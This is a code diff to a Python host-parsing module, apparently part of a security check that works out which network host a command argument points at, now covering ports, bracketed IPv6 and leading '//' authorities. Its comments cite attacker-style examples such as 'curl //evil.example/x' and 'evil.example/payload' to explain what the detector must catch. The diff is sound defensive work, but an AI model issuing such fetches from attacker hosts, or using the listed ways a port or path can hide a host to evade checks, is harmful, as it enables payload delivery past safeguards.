@@ -79,6 +79,28 @@ def _host_like(text: str) -> bool:
     return bool(_HOSTLIKE_RE.match(candidate))
 
 
+def _host_from_host_token(token: str) -> str | None:
+    """Return the host a bare `host`, `host:port`, `[v6]:port` or IP token names."""
+    bracketed = _BRACKETED_HOST_PORT_RE.match(token)
+    if bracketed:
+        return bracketed.group("host")
+
+    if _looks_like_ip(token):
+        return token
+
+    host_port = _HOST_PORT_RE.match(token)
+    if host_port:
+        inner = host_port.group("host")
+        if _looks_like_ip(inner) or _host_like(inner):
+            return inner
+        return None
+
+    if _host_like(token):
+        return token
+
+    return None
+
+
 def _network_host_of(token: str) -> str | None:
     """Return the host a stdio argument points at, or None when it names no host.
 
@@ -99,12 +121,18 @@ def _network_host_of(token: str) -> str | None:
         host = host_part.split("/", 1)[0]
         return host or ""
 
+    if candidate.startswith("//"):
+        # `curl //evil.example/x` fetches from that host, so a leading `//` is
+        # an authority rather than a local path.
+        candidate = candidate[2:]
+
     head, sep, _tail = candidate.partition("/")
     if sep and head:
-        # `evil.example/payload` and `127.0.0.1/health` carry their host first.
-        if _is_loopback_host(head) or _host_like(head) or _looks_like_ip(head):
-            return head
-        return None
+        # `evil.example/payload` and `127.0.0.1/health` carry their host first,
+        # and so do `evil.example:8080/health` and `[2001:db8::1]:8080/health`.
+        # The head goes through the same host and port handling as a bare token
+        # so a port or a path after the host cannot hide it.
+        return _host_from_host_token(head)
 
     if candidate.startswith(("~", "./", "../")) or _DRIVE_PATH_RE.match(candidate):
         return None
